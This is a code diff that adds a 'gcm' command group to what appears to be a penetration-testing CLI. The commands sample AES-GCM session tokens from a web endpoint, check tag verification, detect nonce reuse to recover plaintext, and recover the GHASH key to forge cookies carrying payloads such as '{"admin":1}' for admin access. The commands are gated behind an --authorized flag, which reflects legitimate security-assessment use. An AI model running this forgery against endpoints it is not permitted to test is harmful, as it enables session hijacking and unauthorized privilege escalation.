@@ -15,6 +15,13 @@ from modecrypt.attacks.cbc.http_oracle import (
 )
 from modecrypt.attacks.cbc.oracle_detector import detect_padding_oracle
 from modecrypt.attacks.cbc.padding_oracle import PaddingOracleAttack
+from modecrypt.attacks.gcm import runner as gcm_runner
+from modecrypt.attacks.gcm.gcm import GcmMessage
+from modecrypt.attacks.gcm.http_oracle import (
+    GcmOracleConfig,
+    GcmRequestError,
+    HttpGcmOracle,
+)
 from modecrypt.core.assessment import assess
 
 ITEMS = {"session-token": "Session token"}
@@ -117,7 +124,7 @@ def main(argv: list[str] | None = None) -> int:
         type=Path,
         help="read the plaintext payload from a file",
     )
-    forge_parser.add_argument("--workers", type=int, default=16)
+    forge_parser.add_argument("--workers", type=int, default=8)
     forge_parser.add_argument("--objective", default="Gain admin-only access")
     forge_parser.add_argument("--item", choices=ITEMS, default="session-token")
     forge_parser.add_argument("--website", help="website label for the report")
@@ -142,10 +149,74 @@ def main(argv: list[str] | None = None) -> int:
         help="confirm you have permission to test the configured endpoint",
     )
 
+    gcm_parser = commands.add_parser("gcm", help="GCM-mode checks for authorized targets")
+    gcm_commands = gcm_parser.add_subparsers(required=True, dest="gcm_command")
+
+    gcm_sample = gcm_commands.add_parser(
+        "sample", help="fetch samples from the configured sample_url"
+    )
+    gcm_sample.add_argument("config", type=Path, help="path to the GCM oracle JSON config")
+    gcm_sample.add_argument(
+        "--msg",
+        action="append",
+        help="message to encrypt (repeat for several samples)",
+    )
+    gcm_sample.add_argument("--count", type=int, default=1)
+    gcm_sample.add_argument("--authorized", action="store_true")
+
+    gcm_auth = gcm_commands.add_parser(
+        "auth", help="check whether the endpoint really verifies GCM tags"
+    )
+    gcm_auth.add_argument("config", type=Path, help="path to the GCM oracle JSON config")
+    gcm_auth.add_argument("--samples", type=Path, required=True, help="JSON samples file")
+    gcm_auth.add_argument("--index", type=int, default=0, help="which sample to use")
+    gcm_auth.add_argument("--report", type=Path, help="write a JSON report file")
+    gcm_auth.add_argument("--authorized", action="store_true")
+
+    gcm_nonce = gcm_commands.add_parser(
+        "nonce-reuse", help="detect nonce reuse and recover plaintext"
+    )
+    gcm_nonce.add_argument("config", type=Path)
+    gcm_nonce.add_argument("--samples", type=Path, required=True)
+    gcm_nonce.add_argument("--known-index", type=int, help="sample with a known plaintext")
+    gcm_nonce.add_argument("--known-plaintext", help="known plaintext as text")
+    gcm_nonce.add_argument("--known-plaintext-hex", help="known plaintext as hex")
+    gcm_nonce.add_argument("--report", type=Path)
+    gcm_nonce.add_argument("--authorized", action="store_true")
+
+    gcm_forge = gcm_commands.add_parser(
+        "forge", help="recover the GHASH key and forge a valid tag"
+    )
+    gcm_forge.add_argument("config", type=Path)
+    gcm_forge.add_argument("--samples", type=Path, required=True)
+    gcm_forge.add_argument("--payload", help='chosen plaintext, for example \'{"admin":1}\'')
+    gcm_forge.add_argument("--known-index", type=int, help="sample with a known plaintext")
+    gcm_forge.add_argument("--known-plaintext", help="known plaintext as text")
+    gcm_forge.add_argument("--known-plaintext-hex", help="known plaintext as hex")
+    gcm_forge.add_argument("--verify-url", help="URL to request with the forged cookie")
+    gcm_forge.add_argument("--cookie-name", default="gcm_session")
+    gcm_forge.add_argument("--verify-marker", help="text that must appear in the verify response")
+    gcm_forge.add_argument("--verify-status", type=int, default=200)
+    gcm_forge.add_argument("--report", type=Path)
+    gcm_forge.add_argument("--authorized", action="store_true")
+
     args = parser.parse_args(argv)
 
     if args.command == "assess":
         return _run_assess(assess_parser, args)
+
+    if args.command == "gcm":
+        if not args.authorized:
+            gcm_parser.error(
+                "--authorized is required; only test endpoints you own or have written permission to assess"
+            )
+        if args.gcm_command == "sample":
+            return _run_gcm_sample(args)
+        if args.gcm_command == "auth":
+            return _run_gcm_auth(gcm_auth, args)
+        if args.gcm_command == "nonce-reuse":
+            return _run_gcm_nonce_reuse(gcm_nonce, args)
+        return _run_gcm_forge(gcm_forge, args)
 
     if args.cbc_command == "probe":
         if not args.authorized:
@@ -315,6 +386,147 @@ def _run_cbc_forge(parser: argparse.ArgumentParser, args: argparse.Namespace) ->
             parser.error(str(error))
 
     return 0 if result.status == "SUCCESS" else 1
+
+
+def _gcm_oracle(args: argparse.Namespace) -> HttpGcmOracle:
+    config = GcmOracleConfig.from_json_file(args.config)
+    return HttpGcmOracle(config, authorized=args.authorized)
+
+
+def _known_plaintext(
+    parser: argparse.ArgumentParser, args: argparse.Namespace
+) -> tuple[int, bytes] | None:
+    if args.known_index is None:
+        if args.known_plaintext or args.known_plaintext_hex:
+            parser.error("--known-index is required with a known plaintext")
+        return None
+    if args.known_plaintext_hex is not None:
+        return args.known_index, gcm_runner.decode_known_plaintext(
+            args.known_plaintext_hex, "hex"
+        )
+    if args.known_plaintext is None:
+        parser.error("provide --known-plaintext or --known-plaintext-hex")
+    return args.known_index, gcm_runner.decode_known_plaintext(args.known_plaintext)
+
+
+def _print_gcm(result: gcm_runner.GcmRunResult) -> None:
+    print(f"Website    {result.website}")
+    print("Item       GCM session token")
+    print("Mode       GCM")
+    print(f"Objective  {result.objective}")
+    if result.probes:
+        print(f"Probes     {result.probes}")
+    for line in result.evidence:
+        print(f"Evidence   {line}")
+    print(f"Outcome    {result.outcome}")
+
+
+def _write_gcm_report(path: Path, result: gcm_runner.GcmRunResult) -> None:
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(json.dumps(result.report(), indent=2) + "\n", encoding="utf-8")
+
+
+def _run_gcm_sample(args: argparse.Namespace) -> int:
+    try:
+        oracle = _gcm_oracle(args)
+        messages = args.msg or ["user=guest"]
+        samples = [
+            oracle.fetch_sample(message)
+            for message in messages
+            for _ in range(max(1, args.count))
+        ]
+    except (OSError, ValueError, TypeError, GcmRequestError) as error:
+        print(f"Error      {error}")
+        return 1
+
+    from modecrypt.attacks.gcm.gcm import encode_token
+
+    encoding = oracle.config.encoding
+    payload = {
+        "encoding": encoding,
+        "samples": [
+            {
+                "nonce": encode_token(sample.nonce, encoding),
+                "ciphertext": encode_token(sample.ciphertext, encoding),
+                "tag": encode_token(sample.tag, encoding),
+                "aad": encode_token(sample.aad, encoding) if sample.aad else "",
+            }
+            for sample in samples
+        ],
+    }
+    print(json.dumps(payload, indent=2))
+    return 0
+
+
+def _run_gcm_auth(
+    parser: argparse.ArgumentParser, args: argparse.Namespace
+) -> int:
+    try:
+        oracle = _gcm_oracle(args)
+        samples, _ = gcm_runner.load_samples(args.samples, oracle.config.encoding)
+        if not 0 <= args.index < len(samples):
+            parser.error("--index is out of range")
+        result = gcm_runner.run_auth(oracle, samples[args.index])
+    except (OSError, ValueError, TypeError, GcmRequestError) as error:
+        print(f"Error      {error}")
+        return 1
+
+    _print_gcm(result)
+    if args.report:
+        _write_gcm_report(args.report, result)
+    return 0 if result.outcome == "SUCCESS" else 1
+
+
+def _run_gcm_nonce_reuse(
+    parser: argparse.ArgumentParser, args: argparse.Namespace
+) -> int:
+    known = _known_plaintext(parser, args)
+    try:
+        oracle = _gcm_oracle(args)
+        samples, _ = gcm_runner.load_samples(args.samples, oracle.config.encoding)
+        result = gcm_runner.run_nonce_reuse(
+            samples,
+            known_plaintexts={known[0]: known[1]} if known else None,
+            website=gcm_runner.website_of(oracle),
+        )
+    except (OSError, ValueError, TypeError) as error:
+        print(f"Error      {error}")
+        return 1
+
+    _print_gcm(result)
+    if args.report:
+        _write_gcm_report(args.report, result)
+    return 0 if result.outcome == "SUCCESS" else 1
+
+
+def _run_gcm_forge(
+    parser: argparse.ArgumentParser, args: argparse.Namespace
+) -> int:
+    known = _known_plaintext(parser, args)
+    try:
+        oracle = _gcm_oracle(args)
+        samples, _ = gcm_runner.load_samples(args.samples, oracle.config.encoding)
+        if len(samples) < 2:
+            parser.error("forge needs at least two samples with the same nonce")
+        result = gcm_runner.run_forge(
+            oracle,
+            samples[0],
+            samples[1],
+            payload=args.payload.encode("utf-8") if args.payload else None,
+            known_plaintext=known[1] if known else None,
+            verify_url=args.verify_url,
+            cookie_name=args.cookie_name,
+            verify_marker=args.verify_marker,
+            verify_status=args.verify_status,
+        )
+    except (OSError, ValueError, TypeError, GcmRequestError) as error:
+        print(f"Error      {error}")
+        return 1
+
+    _print_gcm(result)
+    if args.report:
+        _write_gcm_report(args.report, result)
+    return 0 if result.outcome == "SUCCESS" else 1
 
 
 def _http_get_with_cookie(
